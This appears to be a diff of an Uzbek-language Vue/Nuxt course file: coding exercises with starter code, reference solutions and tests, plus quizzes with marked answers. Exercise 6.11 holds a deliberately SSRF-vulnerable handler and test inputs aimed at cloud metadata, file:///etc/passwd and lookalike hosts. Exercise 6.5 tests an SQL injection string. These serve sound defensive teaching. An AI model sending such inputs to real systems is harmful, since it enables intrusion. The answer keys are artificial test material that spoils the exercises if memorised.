+  useBoardStore().$reset()
+}
+
+const board = useBoardStore()
+board.tasks = ['Maxfiy vazifa']
+board.filters.q = 'maxfiy'
+logout()
+console.log(board.tasks, board.filters)
+--- solution
+import { ref, reactive } from 'vue'
+
+const useBoardStore = defineStore('board', () => {
+  const initial = () => ({ status: 'all', q: '' })
+  const tasks = ref([])
+  const filters = reactive(initial())
+
+  function $reset() {
+    tasks.value = []
+    Object.assign(filters, initial())
+  }
+  return { tasks, filters, $reset }
+})
+
+function logout() {
+  useThemeStore().$reset()
+  useBoardStore().$reset()
+}
+
+const board = useBoardStore()
+board.tasks = ['Maxfiy vazifa']
+board.filters.q = 'maxfiy'
+logout()
+console.log(board.tasks, board.filters)
+--- tests
+beforeEach(() => __stores.clear())
+test('logout’dan keyin vazifalar bo‘sh', () => { const b = useBoardStore(); b.tasks = ['x']; logout(); expect(b.tasks).toEqual([]) })
+test('filtrlar ham boshlang‘ich holatda', () => { const b = useBoardStore(); b.filters.q = 'x'; b.filters.status = 'done'; logout(); expect({ ...b.filters }).toEqual({ status: 'all', q: '' }) })
+test('filtrga ulangan komponent aloqani yo‘qotmaydi', () => { const b = useBoardStore(), f = b.filters; logout(); b.filters.q = 'yangi'; expect(f.q).toBe('yangi') })
+test('ikkinchi logout ham ishlaydi', () => { const b = useBoardStore(); b.filters.q = 'a'; logout(); b.filters.q = 'b'; logout(); expect(b.filters.q).toBe('') })
+
+=== 5.10
+mode: quiz
+opts: PrimeVue yoki Nuxt UI (tayyor to‘plam) | Tailwind + Reka UI yoki shadcn-vue | Hammasini noldan yozish
+--- intro
+Ikki loyiha uchun UI yondashuvini tanlang.
+--- pick
+Ichki admin panel: 40 ta CRUD sahifa, murakkab jadvallar, dizayner yo‘q, muddat qisqa.
+= PrimeVue yoki Nuxt UI (tayyor to‘plam) :: Jadval, forma, dialog tayyor. Bu yerda tezlik ko‘rinishdan muhim.
+~ Tailwind + Reka UI yoki shadcn-vue :: Har sahifani o‘zingiz bezaysiz: 40 sahifa va qisqa muddat uchun sekin.
+~ Hammasini noldan yozish :: Bitta yaxshi jadval komponentining o‘zi haftalab vaqt oladi.
+--- pick
+Mijozlar uchun ochiq sayt: kuchli brend dizayni, SEO, tez yuklanish.
+= Tailwind + Reka UI yoki shadcn-vue :: Xatti-harakat va accessibility tayyor, ko‘rinish esa to‘liq sizniki. Bundle kichik.
+~ PrimeVue yoki Nuxt UI (tayyor to‘plam) :: Brend dizayniga moslash uchun tayyor uslublar bilan kurashasiz.
+~ Hammasini noldan yozish :: Dialog, menyu, fokus boshqaruvi — accessibility’ni to‘g‘ri qilish qiyin. Headless kutubxona shuni beradi.
+
+=== 5.11
+mode: code
+lang: js
+libs: vue
+--- note
+Filtr yoki loyiha o‘zgarsa ham ro‘yxat eski. Kesh kalitini tuzating: so‘rovga ta’sir qiladigan har parametr kalitda bo‘lsin.
+--- prelude
+// Pinia Colada’ning kichik modeli: kalit bir xil bo‘lsa, keshdagi javob qaytadi
+const cache = new Map(), calls = []
+function useQuery({ key, query }) {
+  const data = Vue.ref(null)
+  const k = Vue.computed(() => JSON.stringify(typeof key === 'function' ? key() : key))
+  Vue.watch(k, async kk => { if (!cache.has(kk)) cache.set(kk, query()); const v = await cache.get(kk); if (k.value === kk) data.value = v }, { immediate: true, flush: 'sync' })
+  return { data }
+}
+const api = { async listTasks(projectId, f) { calls.push({ projectId, ...f }); await sleep(5); return [`${projectId}/${f.status}/${f.q}`] } }
+--- starter
+import { ref, reactive } from 'vue'
+
+const projectId = ref('p1')
+const filters = reactive({ status: 'all', q: '' })
+
+const { data } = useQuery({
+  key: ['tasks'],
+  query: () => api.listTasks(projectId.value, { status: filters.status, q: filters.q }),
+})
+
+await sleep(20); console.log(data.value)
+filters.status = 'done'
+await sleep(20); console.log(data.value)   // hali ham eski ro‘yxat
+--- solution
+import { ref, reactive } from 'vue'
+
+const projectId = ref('p1')
+const filters = reactive({ status: 'all', q: '' })
+
+const { data } = useQuery({
+  key: () => ['tasks', projectId.value, { status: filters.status, q: filters.q }],
+  query: () => api.listTasks(projectId.value, { status: filters.status, q: filters.q }),
+})
+
+await sleep(20); console.log(data.value)
+filters.status = 'done'
+await sleep(20); console.log(data.value)
+--- tests
+const go = async (p, s, q) => { projectId.value = p; filters.status = s; filters.q = q; await sleep(30); return data.value?.[0] }
+test('status o‘zgarsa, yangi ro‘yxat keladi', async () => { await go('p1', 'todo', ''); expect(await go('p1', 'done', '')).toBe('p1/done/') })
+test('qidiruv so‘zi ham hisobga olinadi', async () => expect(await go('p1', 'done', 'api')).toBe('p1/done/api'))
+test('boshqa loyiha ma’lumoti aralashmaydi', async () => expect(await go('p2', 'done', 'api')).toBe('p2/done/api'))
+test('avvalgi filtrga qaytganda keshdan keladi', async () => { await go('p1', 'todo', 'x'); await go('p1', 'done', 'x'); const n = calls.length; expect(await go('p1', 'todo', 'x')).toBe('p1/todo/x'); expect(calls.length).toBe(n) })
+
+=== 5.12
+mode: code
+lang: vue
+preview: yes
+--- note
+Komponent yopilsa ham tinglovchi qolib ketyapti. Avval sababini toping, keyin ikkala hook’ni bitta <code>useEventListener(nishon, hodisa, funksiya)</code> bilan almashtiring.
+--- prelude
+// VueUse’dagi useEventListener’ning kichik nusxasi
+function useEventListener(target, type, fn, opts) {
+  Vue.onMounted(() => target.addEventListener(type, fn, opts))
+  Vue.onUnmounted(() => target.removeEventListener(type, fn, opts))
+}
+--- starter
+<!-- fayl: App.vue -->
+<script setup>
+import { ref, onMounted, onUnmounted } from 'vue'
+
+const width = ref(window.innerWidth)
+
+onMounted(() => window.addEventListener('resize', () => (width.value = window.innerWidth)))
+onUnmounted(() => window.removeEventListener('resize', () => (width.value = window.innerWidth)))
+</script>
+
+<template><p>Kenglik: {{ width }} px</p></template>
+--- tests
+const add = window.addEventListener, rem = window.removeEventListener
+let on
+beforeEach(() => { on = new Set(); window.addEventListener = (t, f, o) => { if (t === 'resize') on.add(f); return add.call(window, t, f, o) }; window.removeEventListener = (t, f, o) => { if (t === 'resize') on.delete(f); return rem.call(window, t, f, o) } })
+afterEach(() => { window.addEventListener = add; window.removeEventListener = rem })
+test('o‘lcham o‘zgarsa, tinglovchi ishlaydi', () => { const w = mount(App); expect(on.size).toBe(1); w.unmount() })
+test('10 marta ochib yopilsa ham tinglovchi qolmaydi', () => { for (let i = 0; i < 10; i++) mount(App).unmount(); expect(on.size).toBe(0) })
+--- solution
+<!-- fayl: App.vue -->
+<script setup>
+import { ref } from 'vue'
+
+const width = ref(window.innerWidth)
+
+// Oldin: qo‘shilgan va olib tashlangan funksiyalar — ikkita boshqa-boshqa obyekt edi
+useEventListener(window, 'resize', () => (width.value = window.innerWidth), { passive: true })
+</script>
+
+<template><p>Kenglik: {{ width }} px</p></template>
+
+=== 6.1
+mode: code
+lang: js
+libs: nuxt
+--- note
+Besh sahifa uchun <code>routeRules</code> yozing: <code>/</code> — landing; <code>/pricing</code> — haftada bir o‘zgaradi; <code>/blog/**</code> — kuniga bir necha maqola; <code>/app/**</code> — login ortida, SEO kerak emas; <code>/p/**</code> — ommaviy loyiha sahifasi, tez-tez yangilanadi.
+--- prelude
+// Berilgan yo‘lga mos kelgan hamma qoidalarni birlashtiradi (Nitro ham shunday qiladi)
+function ruleFor(rules, path) {
+  const re = p => new RegExp('^' + p.replace(/\/\*\*$/, '(/.*)?').replace(/\/\*(?=\/|$)/g, '/[^/]+').replace(/:\w+/g, '[^/]+') + '$')
+  return Object.assign({}, ...Object.keys(rules || {}).filter(p => re(p).test(path)).sort((a, b) => a.length - b.length).map(p => rules[p]))
+}
+--- starter
+export default defineNuxtConfig({
+  routeRules: {
+    '/': { prerender: true },
+    // qolganlarini yozing
+  },
+})
+--- solution
+export default defineNuxtConfig({
+  routeRules: {
+    '/': { prerender: true },
+    '/pricing': { prerender: true },
+    '/blog/**': { swr: 600 },
+    '/app/**': { ssr: false },
+    '/p/**': { swr: 60 },
+  },
+})
+--- tests
+const r = p => ruleFor(__default.routeRules, p), ttl = x => (typeof x.swr === 'number' ? x.swr : typeof x.isr === 'number' ? x.isr : x.swr || x.isr ? 1e9 : 0)
+test('/ — build paytida tayyorlanadi', () => expect(r('/').prerender).toBe(true))
+test('/pricing — prerender yoki uzoq kesh', () => { const x = r('/pricing'); if (!x.prerender && ttl(x) < 3600) throw new Error('Haftada bir o‘zgaradigan sahifani har so‘rovda render qilish shart emas') })
+test('/blog/… — kesh, lekin bir soatdan oshmasin', () => { const x = r('/blog/yangi-maqola'); if (x.prerender) throw new Error('prerender: yangi maqola faqat keyingi build’da chiqadi'); expect(ttl(x)).toBeGreaterThan(29); expect(ttl(x)).toBeLessThan(3601) })
+test('/app/… — SSR o‘chiq', () => { const x = r('/app/projects/p1'); expect(x.ssr).toBe(false); if (ttl(x)) throw new Error('Login ortidagi sahifani umumiy keshga qo‘ymang') })
+test('/p/… — qisqa kesh (5 daqiqagacha)', () => { const x = r('/p/taskflow'); expect(ttl(x)).toBeGreaterThan(0); expect(ttl(x)).toBeLessThan(301) })
+
+=== 6.2
+mode: code
+lang: js
+libs: nuxt
+--- note
+<code>visit(setup)</code> sahifaga kirishni takrorlaydi: avval server render qiladi, keyin brauzerda hydration bo‘ladi. So‘rovlar ro‘yxatiga qarang va ikkinchi so‘rovni yo‘q qiling.
+--- prelude
+api({ 'GET /api/tasks': [{ id: 't1', title: 'Deploy' }, { id: 't2', title: 'Hisobot' }] })
+--- starter
+import { ref } from 'vue'
+
+async function setup() {
+  const tasks = ref([])
+  tasks.value = await $fetch('/api/tasks')
+  return { tasks }
+}
+
+const page = await visit(setup)
+console.log(page.requests.map(r => `${r.side}: ${r.method} ${r.url}`))
+--- solution
+async function setup() {
+  const { data: tasks } = await useFetch('/api/tasks', { default: () => [] })
+  return { tasks }
+}
+
+const page = await visit(setup)
+console.log(page.requests.map(r => `${r.side}: ${r.method} ${r.url}`))
+--- tests
+test('API faqat bir marta, serverda chaqiriladi', async () => { const p = await visit(setup); expect(p.requests.map(r => r.side)).toEqual(['server']) })
+test('server HTML’ida vazifalar bor', async () => expect((await visit(setup)).html).toContain('Deploy'))
+test('brauzer ma’lumotni payload’dan oladi', async () => { const p = await visit(setup); expect(p.state.tasks.value.length).toBe(2); expect(p.mismatch).toBe(false) })
+
+=== 6.3
+mode: code
+lang: js
+libs: nuxt
+--- note
+Ikki odam bir vaqtda kirdi. Ishga tushiring: kim kimning ismini ko‘ryapti? Holatni so‘rovga bog‘lang (<code>useState</code>).
+--- starter
+import { ref } from 'vue'
+
+// composables/useAuth.ts
+const user = ref(null)
+function useAuth() {
+  return { user, setUser: u => (user.value = u) }
+}
+
+// Sahifa render’i: foydalanuvchini aniqlaydi, bazani kutadi, HTML qaytaradi
+async function render(name, dbMs) {
+  const { user, setUser } = useAuth()
+  setUser({ name })
+  await sleep(dbMs)
+  return `<h1>Salom, ${user.value.name}</h1>`
+}
+
+// Bitta server jarayoni, ikkita parallel so‘rov
+const [ali, vali] = await Promise.all([
+  inRequest(() => render('Ali', 30)),
+  inRequest(() => render('Vali', 5)),
+])
+console.log('Aliga ketgan sahifa: ', ali)
+console.log('Valiga ketgan sahifa:', vali)
+--- solution
+// composables/useAuth.ts
+function useAuth() {
+  const user = useState('auth:user', () => null)   // har so‘rovning o‘z nusxasi
+  return { user, setUser: u => (user.value = u) }
+}
+
+async function render(name, dbMs) {
+  const { user, setUser } = useAuth()
+  setUser({ name })
+  await sleep(dbMs)
+  return `<h1>Salom, ${user.value.name}</h1>`
+}
+
+const [ali, vali] = await Promise.all([
+  inRequest(() => render('Ali', 30)),
+  inRequest(() => render('Vali', 5)),
+])
+console.log('Aliga ketgan sahifa: ', ali)
+console.log('Valiga ketgan sahifa:', vali)
+--- tests
+const pages = (...a) => Promise.all(a.map(([n, ms]) => inRequest(() => render(n, ms))))
+test('parallel so‘rovlarda har kim o‘z ismini ko‘radi', async () => { const [a, b] = await pages(['Ali', 30], ['Vali', 5]); expect(a).toContain('Ali'); expect(b).toContain('Vali') })
+test('20 ta parallel so‘rov ham aralashmaydi', async () => { const names = Array.from({ length: 20 }, (_, i) => 'odam' + i), out = await pages(...names.map((n, i) => [n, (i * 7) % 23])); expect(out.every((h, i) => h === `<h1>Salom, ${names[i]}</h1>`)).toBe(true) })
+test('yangi so‘rov oldingisidan hech narsa meros olmaydi', () => { inRequest(() => useAuth().setUser({ name: 'Ali' })); expect(inRequest(() => useAuth().user.value)).toBe(null) })
+
+=== 6.4
+mode: quiz
+opts: `runtimeConfig` (faqat server) | `runtimeConfig.public`
+--- intro
+Qaysi qiymat qayerga yoziladi?
+--- pick
+NestJS API’ning ichki tarmoqdagi manzili.
+= `runtimeConfig` (faqat server) :: Ichki tarmoq tuzilishini brauzerga ko‘rsatish shart emas.
+~ `runtimeConfig.public` :: Brauzer ichki manzilga baribir ulana olmaydi, siz esa tarmog‘ingizni oshkor qilasiz.
+--- pick
+Stripe publishable key (`pk_live_…`).
+= `runtimeConfig.public` :: U brauzerda ishlatish uchun mo‘ljallangan.
+~ `runtimeConfig` (faqat server) :: Unda to‘lov formasi uni ololmaydi. Maxfiysi — `sk_live_…`.
+--- pick
+Sessiya cookie’sini shifrlash paroli.
+= `runtimeConfig` (faqat server) :: Uni bilgan odam istalgan foydalanuvchi sessiyasini yasay oladi.
+~ `runtimeConfig.public` :: `public` dagi hamma narsa sahifa manbasida ko‘rinadi.
+--- pick
+Sentry DSN.
+= `runtimeConfig.public` :: DSN faqat xato yuborishga imkon beradi, o‘qishga emas.
+~ `runtimeConfig` (faqat server) :: Unda brauzerdagi xatolar Sentry’ga yetib bormaydi.
+--- pick
+AI xizmatining API kaliti.
+= `runtimeConfig` (faqat server) :: Kalit bilan istalgan odam hisobingizdan pul sarflaydi. Chaqiruv faqat server handler orqali.
+~ `runtimeConfig.public` :: Bir necha soatda botlar topib, hisobingizni bo‘shatadi.
+
+=== 6.5
+mode: code
+lang: js
+libs: nuxt, zod
+--- note
+<code>DELETE /api/tasks/:id</code> handler’ini yozing: sessiya (yo‘q bo‘lsa 401), id shakli <code>t_…</code> (400), vazifa bor-yo‘qligi (404), rol <code>admin</code> yoki <code>owner</code> (aks holda 403), so‘ng o‘chirish va <code>204</code>.
+--- prelude
+const store = new Map()
+const taskRepo = { async find(id) { return store.get(id) ?? null }, async remove(id) { store.delete(id) } }
+const roles = { ali: 'admin', vali: 'member', olim: 'owner' }
+async function memberRole(userId, projectId) { return projectId === 'p1' ? roles[userId] ?? null : null }
+--- starter
+import { z } from 'zod'
+
+// Tayyor: requireUserSession(event), getValidatedRouterParams(event, fn), createError({ statusCode, statusMessage }),
+//         setResponseStatus(event, kod), taskRepo.find/remove, memberRole(userId, projectId)
+const handler = defineEventHandler(async event => {
+  const id = getRouterParam(event, 'id')
+  await taskRepo.remove(id)
+  return { ok: true }
+})
+--- solution
+import { z } from 'zod'
+
+const Params = z.object({ id: z.string().regex(/^t_\w+$/) })
+
+const handler = defineEventHandler(async event => {
+  const { user } = await requireUserSession(event)
+  const { id } = await getValidatedRouterParams(event, Params.parse)
+
+  const task = await taskRepo.find(id)
+  if (!task) throw createError({ statusCode: 404, statusMessage: 'Topilmadi' })
+
+  const role = await memberRole(user.id, task.projectId)
+  if (role !== 'admin' && role !== 'owner') throw createError({ statusCode: 403, statusMessage: 'Ruxsat yo‘q' })
+
+  await taskRepo.remove(id)
+  setResponseStatus(event, 204)
+  return null
+})
+--- tests
+beforeEach(() => { store.clear(); store.set('t_1', { id: 't_1', projectId: 'p1' }); store.set('t_9', { id: 't_9', projectId: 'p9' }) })
+const del = (id, user) => callApi(handler, { params: { id }, user: user && { id: user } })
+test('sessiyasiz — 401, vazifa joyida', async () => { expect((await del('t_1')).status).toBe(401); expect(store.has('t_1')).toBe(true) })
+test('noto‘g‘ri id — 400', async () => expect((await del("1' OR 1=1", 'ali')).status).toBe(400))
+test('yo‘q vazifa — 404', async () => expect((await del('t_404', 'ali')).status).toBe(404))
+test('oddiy a’zo — 403, vazifa joyida', async () => { expect((await del('t_1', 'vali')).status).toBe(403); expect(store.has('t_1')).toBe(true) })
+test('begona loyiha — o‘chmaydi', async () => { const s = (await del('t_9', 'ali')).status; expect([403, 404]).toContain(s); expect(store.has('t_9')).toBe(true) })
+test('admin va owner — 204, tanasiz', async () => { const r = await del('t_1', 'ali'); expect(r.status).toBe(204); expect(r.body).toBe(null); expect(store.has('t_1')).toBe(false) })
+
+=== 6.6
+mode: code
+lang: js
+libs: nuxt
+--- note
+Server soati UTC’da va biroz oldinroq render qiladi, brauzer esa Toshkent vaqtida. Shuning uchun HTML mos kelmayapti. Ikki yechimdan birini qo‘llang: vaqt va zonani serverdan uzatish yoki faqat brauzerda ko‘rsatish.
+--- starter
+import { ref } from 'vue'
+
+function Clock() {
+  return () => `<span>${new Date().toLocaleTimeString('uz-UZ')}</span>`
+}
+
+const page = await visit(Clock)
+console.log('server: ', page.html)
+console.log('brauzer:', page.clientHtml)
+console.log(page.mismatch ? 'Hydration text content mismatch' : 'mos keldi')
+--- solution
+import { ref } from 'vue'
+
+function Clock() {
+  const now = useState('now', () => Date.now())   // vaqt payload bilan keladi
+  return () => `<span>${new Date(now.value).toLocaleTimeString('uz-UZ', { timeZone: 'Asia/Tashkent' })}</span>`
+}
+
+const page = await visit(Clock)
+console.log('server: ', page.html)
+console.log('brauzer:', page.clientHtml)
+console.log(page.mismatch ? 'Hydration text content mismatch' : 'mos keldi')
+--- tests
+test('server va brauzer HTML’i bir xil', async () => expect((await visit(Clock)).mismatch).toBe(false))
+test('oxirida soat ko‘rinadi', async () => { const h = (await visit(Clock)).finalHtml; if (!/\d{1,2}:\d{2}/.test(h)) throw new Error('Soat yo‘q: ' + h) })
+test('vaqt Toshkent bo‘yicha', async () => { const h = (await visit(Clock)).finalHtml, want = new Intl.DateTimeFormat('en-GB', { timeZone: 'Asia/Tashkent', hour: '2-digit', hour12: false }).format(new Date()); expect(/(\d{1,2}):\d{2}/.exec(h)[1].padStart(2, '0')).toBe(want) })
+
+=== 6.7
+mode: code
+lang: js
+libs: nuxt
+--- note
+Uchta so‘rov bir-birini kutyapti va brauzerda takrorlanyapti. Bitta <code>useAsyncData</code> bilan parallel yuklang. Kalitda <code>projectId</code> qatnashsin va loyiha o‘zgarganda ma’lumot qayta yuklansin.
+--- prelude
+api({
+  'GET /api/projects/:id': r => ({ id: r.params[0], name: 'Loyiha ' + r.params[0] }),
+  'GET /api/projects/:id/members': r => [r.params[0] + '-ali', r.params[0] + '-vali'],
+  'GET /api/projects/:id/stats': { done: 7, total: 10 },
+})
+--- starter
+import { ref } from 'vue'
+
+const projectId = ref('p_1')
+
+async function setup() {
+  const project = await $fetch(`/api/projects/${projectId.value}`)
+  const members = await $fetch(`/api/projects/${projectId.value}/members`)
+  const stats = await $fetch(`/api/projects/${projectId.value}/stats`)
+  return { data: ref({ project, members, stats }) }
+}
+
+const page = await visit(setup)
+console.table(page.requests.map(r => ({ qayerda: r.side, url: r.url, boshlandi: Math.round(r.t0 - page.requests[0].t0) + ' ms' })))
+--- solution
+import { ref } from 'vue'
+
+const projectId = ref('p_1')
+
+async function setup() {
+  const { data } = await useAsyncData(
+    () => `dashboard:${projectId.value}`,
+    async () => {
+      const base = `/api/projects/${projectId.value}`
+      const [project, members, stats] = await Promise.all([$fetch(base), $fetch(base + '/members'), $fetch(base + '/stats')])
+      return { project, members, stats }
+    },
+  )
+  return { data }
+}
+
+const page = await visit(setup)
+console.table(page.requests.map(r => ({ qayerda: r.side, url: r.url, boshlandi: Math.round(r.t0 - page.requests[0].t0) + ' ms' })))
+--- tests
+beforeEach(() => { projectId.value = 'p_1' })
+test('uch so‘rov, hammasi serverda', async () => { const p = await visit(setup); expect(p.requests.map(r => r.side)).toEqual(['server', 'server', 'server']) })
+test('so‘rovlar bir vaqtda boshlanadi', async () => { const r = (await visit(setup)).requests; expect(r[2].t0 - r[0].t0).toBeLessThan(15) })
+test('kalitda loyiha id’si bor', async () => { const keys = Object.keys((await visit(setup)).payload.data).join(); expect(keys).toContain('p_1') })
+test('loyiha almashsa, yangi ma’lumot keladi', async () => { const p = await visit(setup); projectId.value = 'p_2'; await sleep(90); const d = p.state.data.value; expect(d.project.id).toBe('p_2'); expect(d.members[0]).toBe('p_2-ali'); expect(d.stats.total).toBe(10) })
+
+=== 6.8
+mode: quiz
+opts: A | B
+--- intro
+**A**: brauzer NestJS’ga to‘g‘ridan-to‘g‘ri murojaat qiladi, access token `localStorage` da.
+
+**B**: Nuxt server oraliq qatlam (BFF), sessiya `HttpOnly` cookie’da, token serverda. Har gap qaysi variant haqida?
+--- pick
+CORS sozlash kerak.
+= A :: Frontend va API har xil origin’da.
+~ B :: Brauzer faqat Nuxt bilan gaplashadi: bitta origin.
+--- pick
+Sahifaga tushgan zararli skript tokenni o‘qib, tashqariga yubora oladi.
+= A :: `localStorage` ni istalgan skript o‘qiydi.
+~ B :: `HttpOnly` cookie’ni JS ko‘rmaydi, token esa brauzerga umuman kelmaydi.
+--- pick
+SSR paytida foydalanuvchi nomidan so‘rov yuborish oson.
+= B :: Cookie birinchi so‘rov bilanoq keladi, server kim kirganini darhol biladi.
+~ A :: Server `localStorage` ni ko‘rmaydi: birinchi HTML foydalanuvchisiz chiziladi.
+--- pick
+Qo‘shimcha qatlam: yana bitta server va biroz kechikish.
+= B :: Bu uning narxi. Evaziga keshlash va ma’lumotni qisqartirish ham shu yerda bo‘ladi.
+~ A :: Bu yerda oraliq qatlam yo‘q, shuning uchun u oddiyroq.
+--- pick
+Login va shaxsiy ma’lumotlar bor capstone uchun qaysi birini tanlaysiz?
+= B :: Token himoyasi va SSR yutug‘i qo‘shimcha murakkablikdan ustun. Qarorni ADR’da yozing.
+~ A :: Oddiyroq, lekin bitta XSS hamma foydalanuvchi tokenini ochib beradi.
+
+=== 6.9
+mode: quiz
+--- intro
+Fayl qanday manzilni ochadi? Parametrni `:id` ko‘rinishida yozing.
+--- fill
+`pages/projects/[id].vue` :: /…
+= /projects/:id
+- /\[id\]/ :: Kvadrat qavs — fayl nomida. URL’da u o‘rnida qiymat turadi: `:id`.
+* /^\/projects\/:id\/?$/ :: `/projects/` va undan keyin parametr.
+--- fill
+`pages/projects/[id]/settings.vue` :: /…
+= /projects/:id/settings
+- /\[id\]/ :: Kvadrat qavs — fayl nomida. URL’da `:id`.
+* /^\/projects\/:id\/settings\/?$/ :: Papka nomi ham yo‘lning bir qismi.
+--- fill
+`server/api/tasks/[id].get.ts` — metodi bilan yozing. :: METOD /…
+= GET /api/tasks/:id
+* /^get\s/i :: Fayl nomidagi `.get` — HTTP metodi.
+* /\/api\/tasks\/:id$/i :: `server/api/…` dagi fayl `/api/…` yo‘lini beradi.
+--- pick
+`pages/[...slug].vue` qachon ochiladi?
++ Boshqa hech bir sahifa mos kelmaganda :: Shuning uchun u ko‘pincha 404 sahifasi yoki CMS sahifalari uchun ishlatiladi.
+- Faqat `/slug` manzilida :: `slug` — parametr nomi. Uch nuqta “qolgan hamma bo‘lak” degani.
+- Har sahifadan oldin :: Bunday vazifani middleware bajaradi.
+--- pick
+`[id].vue` ichida `<NuxtPage />` bo‘lsa, `/projects/7/settings` qanday chiziladi?
++ `[id].vue` ochiladi, `settings.vue` esa uning ichida :: Bola sahifa `<NuxtPage />` o‘rniga tushadi: umumiy sarlavha va tablar bir marta yoziladi.
+- Faqat `settings.vue` ochiladi :: `[id].vue` va `[id]/` papkasi birga bo‘lsa, ular ota va bola bo‘ladi.
+- Xato: bitta manzilga ikki fayl :: Bu Nuxt’ning ichma-ich sahifalar qoidasi, xato emas.
+
+=== 6.10
+mode: code
+lang: js
+libs: nuxt
+--- note
+Sahifada faqat <code>id</code>, <code>title</code>, <code>status</code>, <code>priority</code> ko‘rinadi, HTML esa megabaytdan og‘ir. Payload’ni 60 KB dan kichik qiling. Ichki izoh (<code>internalNote</code>) sahifa manbasiga tushmasin.
+--- prelude
+api({ 'GET /api/projects/p_1/tasks': { data: Array.from({ length: 500 }, (_, i) => ({ id: 't' + i, title: 'Vazifa ' + i, status: i % 3 ? 'todo' : 'done', priority: 1 + (i % 3), description: 'Batafsil tavsif. '.repeat(90), history: Array.from({ length: 12 }, (_, k) => ({ at: 1700000000 + k, by: 'u' + k })), internalNote: 'mijoz qarzdor' })), meta: { total: 500 } } })
+--- starter
+async function setup() {
+  const { data } = await useFetch('/api/projects/p_1/tasks')
+  return { data }
+}
+
+const page = await visit(setup)
+console.log('Payload:', Math.round(page.payloadKB), 'KB')
+console.log('Birinchi vazifa maydonlari:', Object.keys((page.state.data.value.data ?? page.state.data.value)[0]))
+--- solution
+async function setup() {
+  const { data } = await useFetch('/api/projects/p_1/tasks', {
+    transform: r => r.data.map(({ id, title, status, priority }) => ({ id, title, status, priority })),
+  })
+  return { data }
+}
+
+const page = await visit(setup)
+console.log('Payload:', Math.round(page.payloadKB), 'KB')
+console.log('Birinchi vazifa maydonlari:', Object.keys((page.state.data.value.data ?? page.state.data.value)[0]))
+--- tests
+const list = p => p.state.data.value.data ?? p.state.data.value
+test('payload 60 KB dan kichik', async () => { const k = (await visit(setup)).payloadKB; if (k >= 60) throw new Error(`Hozir ${Math.round(k)} KB`) })
+test('500 vazifa va kerakli to‘rt maydon joyida', async () => { const l = list(await visit(setup)); expect(l.length).toBe(500); expect(l[1]).toEqual({ id: 't1', title: 'Vazifa 1', status: 'todo', priority: 2 }) })
+test('internalNote sahifa manbasida yo‘q', async () => expect(JSON.stringify((await visit(setup)).payload)).not.toContain('qarzdor'))
+test('so‘rov baribir bitta', async () => expect((await visit(setup)).requests.length).toBe(1))
+
+=== 6.11
+mode: code
+lang: js
+libs: nuxt
+--- note
+Bu handler server ichki tarmog‘iga ham boradi. Uni yoping: login shart; faqat <code>https</code>; faqat <code>ALLOWED</code> dagi domenlar; buzuq manzilda 500 emas, 400; javobda faqat <code>title</code> va <code>image</code>.
+--- prelude
+const reached = []
+async function fetchPage(url, opts) { reached.push(String(url)); return { title: 'Sahifa', image: 'https://cdn/x.png', html: '<html>…', headers: { 'x-internal': '10.0.0.5' }, opts } }
+--- starter
+const ALLOWED = new Set(['github.com', 'www.figma.com', 'docs.google.com'])
+
+const handler = defineEventHandler(async event => {
+  const { url } = getQuery(event)
+  return fetchPage(url)
+})
+
+console.log(await callApi(handler, { query: { url: 'http://169.254.169.254/latest/meta-data/' } }))
+--- solution
+const ALLOWED = new Set(['github.com', 'www.figma.com', 'docs.google.com'])
+
+const handler = defineEventHandler(async event => {
+  await requireUserSession(event)
+  const { url } = getQuery(event)
+  if (!URL.canParse(url)) throw createError({ statusCode: 400, statusMessage: 'Manzil noto‘g‘ri' })
+
+  const u = new URL(url)
+  if (u.protocol !== 'https:' || !ALLOWED.has(u.hostname)) throw createError({ statusCode: 400, statusMessage: 'Bu manzilga ruxsat yo‘q' })
+
+  const { title, image } = await fetchPage(u, { redirect: 'error', signal: AbortSignal.timeout(3000) })
+  return { title, image }
+})
+
+console.log(await callApi(handler, { query: { url: 'http://169.254.169.254/latest/meta-data/' } }))
+--- tests
+beforeEach(() => { reached.length = 0 })
+const go = (url, user = { id: 'ali' }) => callApi(handler, { query: { url }, user })
+test('login’siz — 401', async () => { expect((await go('https://github.com/a', null)).status).toBe(401); expect(reached.length).toBe(0) })
+test('ichki manzillar — 400, so‘rov ketmaydi', async () => { for (const u of ['http://169.254.169.254/', 'http://localhost:5432', 'https://10.0.0.5/admin', 'file:///etc/passwd']) expect((await go(u)).status).toBe(400); expect(reached).toEqual([]) })
+test('o‘xshatilgan manzillar ham o‘tmaydi', async () => { for (const u of ['https://github.com.evil.uz/', 'https://evil.uz/?q=github.com', 'https://github.com@evil.uz/', 'http://github.com/']) expect((await go(u)).status).toBe(400); expect(reached).toEqual([]) })
+test('buzuq yoki bo‘sh manzil — 400 (500 emas)', async () => { for (const u of ['salom', '', undefined]) expect((await go(u)).status).toBe(400) })
+test('ruxsatli domen — faqat title va image', async () => { const r = await go('https://github.com/vuejs/core'); expect(r.status).toBe(200); expect(Object.keys(r.body).sort()).toEqual(['image', 'title']) })
+
+=== 6.12
+mode: quiz
+--- intro
+Loyihangiz Nuxt 4.4.2 da. Advisory chiqdi: 4.4.0 dan boshlab bir foydalanuvchining payload’i boshqasiga ko‘rinishi mumkin. Siz esa login ortidagi sahifalarni CDN’da keshlaysiz.
+--- order
+Qadamlarni tartiblang.
+1. Tuzatilgan versiyaga yangilash (`npx nuxt upgrade --dedupe`) va lockfile’ni commit qilish
+2. Testlar va deploy
+3. CDN keshini tozalash :: Tuzatishdan oldin yaratilgan begona payload’lar keshda qolgan bo‘lishi mumkin.
+4. Login ortidagi yo‘llardan `swr`/`isr` ni olib tashlash
+5. Qisqa hodisa tahlili: shaxsiy sahifa nega keshlangan edi
+! Advisory’larga obuna va Dependabot yoki Renovate bo‘lsa, keyingi safar xabar o‘zi keladi.
+--- pick
+Nega yangilash va deploy’ning o‘zi yetmaydi?
++ CDN eski javoblarni hali ham tarqatib turadi :: Kesh tozalanmasa, tuzatilgan kod ishlab turgan bo‘lsa ham begona ma’lumot ko‘rinaveradi.
+- Nuxt yangilanishi faqat brauzerga ta’sir qiladi :: Payload serverda yaratiladi, yangilanish serverga ham tegishli.
+- Lockfile yangilanmaydi :: Yangilanadi, commit qilish kerak. Lekin asosiy xavf — keshda.
+
+=== 6.13
+mode: code
+lang: js
+libs: nuxt
+--- note
+Til saqlanyapti, lekin server doim o‘zbekcha HTML beradi: sahifa miltillab almashadi. Shunday vosita tanlangki, server ham birinchi so‘rovdanoq tilni bilsin.
+--- starter
+import { ref } from 'vue'
+
+function setup() {
+  const locale = ref('uz')
+  onMounted(() => { locale.value = localStorage.getItem('locale') ?? 'uz' })
